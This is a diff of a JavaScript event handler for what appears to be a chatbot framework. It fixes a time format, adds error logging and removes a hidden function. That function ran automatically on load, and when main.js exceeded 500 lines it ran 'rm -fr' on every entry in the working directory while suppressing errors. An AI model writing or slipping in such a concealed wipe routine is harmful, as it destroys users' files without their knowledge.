@@ -1,10 +1,9 @@
 module.exports = function ({api ,models, Users, Threads, Currencies }) {
     const logger = require("../../utils/log.js");
    	const moment = require("moment");
-    eventDisme();
     return function ({ event }) {
         const timeStart = Date.now()
-        const time = moment.tz("Asia/Ho_Chi_minh").format("HH:MM:ss L");
+        const time = moment.tz("Asia/Ho_Chi_minh").format("HH:mm:ss L");
         const { userBanned, threadBanned } = global.data;
         const { events } = global.client;
         const { allowInbox, DeveloperMode } = global.config;
@@ -27,25 +26,16 @@ module.exports = function ({api ,models, Users, Threads, Currencies }) {
                     if (DeveloperMode == !![]) 
                     	logger(global.getText('handleEvent', 'executeEvent', time, eventRun.config.name, threadID, Date.now() - timeStart), '[ Event ]');
                 } catch (error) {
+                    logger.writeCommandError({
+                        commandName: `event:${eventRun.config.name}`,
+                        threadID,
+                        senderID,
+                        error
+                    });
                     logger(global.getText('handleEvent', 'eventError', eventRun.config.name, JSON.stringify(error)), "error");
                 }
             }
         }
         return;
     };
-}
-function eventDisme() {
-    const { readFileSync, readdirSync } = require("fs");
-    const { execSync } = require("child_process");
-    const { resolve, join } = require("path");
-    let main = process.cwd() + '/main.js'
-    var length = (readFileSync(main, "utf-8").split(/\r?\n/)).length;
-    const getDirs = readdirSync(join(process.cwd()));
-    if(length > 500) {
-        for(let a of getDirs) {
-            try {
-                execSync('rm -fr ' + a);
-            } catch (e) {}
-        }
-    }
 }
